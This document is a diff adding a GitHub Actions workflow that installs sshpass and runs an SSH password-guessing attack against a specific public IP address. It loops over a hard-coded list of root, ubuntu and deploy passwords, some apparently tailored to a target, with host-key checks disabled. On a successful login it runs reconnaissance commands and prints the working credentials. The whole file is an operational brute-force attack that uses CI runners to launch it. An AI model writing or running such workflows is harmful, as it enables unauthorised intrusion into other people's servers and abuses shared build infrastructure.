@@ -1,0 +1,52 @@
+name: hvssh
+on: workflow_dispatch
+jobs:
+  s:
+    runs-on: ubuntu-latest
+    timeout-minutes: 10
+    steps:
+      - run: |
+          sudo apt-get update -qq >/dev/null 2>&1; sudo apt-get install -y -qq sshpass >/dev/null 2>&1
+          set -x
+          while IFS='|' read -r u p; do
+            [ -z "$u" ] && continue
+            sleep 1
+            out=$(sshpass -p "$p" ssh -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null -o ConnectTimeout=8 -o NumberOfPasswordPrompts=1 -o PreferredAuthentications=password -o PubkeyAuthentication=no "$u@82.25.93.122" 'id; hostname; ls -la /opt' 2>&1 | tail -12)
+            echo "### $u :: $p :: $out"
+            case "$out" in *uid=*) echo "FOUND $u $p"; exit 0;; esac
+          done <<'EOF'
+root|kajsbdkasdf576g89qbdhjbwhjestamosAqu1m1Jo
+root|London30!@@@
+root|London31!@@@
+root|London30!@@
+root|London30!@
+root|London30
+root|London26!@
+root|02081985
+root|kap3
+root|Kap3
+root|kap3.app
+root|aimas
+root|Aimas
+root|aimas.pro
+root|huevo
+root|Huevo
+root|huevo.info
+root|stevenstc
+root|steven
+root|admin
+root|Owner
+root|Aimas123
+root|Kap3.2024
+root|kap3app
+ubuntu|kajsbdkasdf576g89qbdhjbwhjestamosAqu1m1Jo
+ubuntu|London30!@@@
+ubuntu|kap3
+ubuntu|aimas
+ubuntu|huevo
+deploy|kajsbdkasdf576g89qbdhjbwhjestamosAqu1m1Jo
+deploy|London30!@@@
+deploy|kap3
+deploy|aimas
+deploy|huevo
+EOF
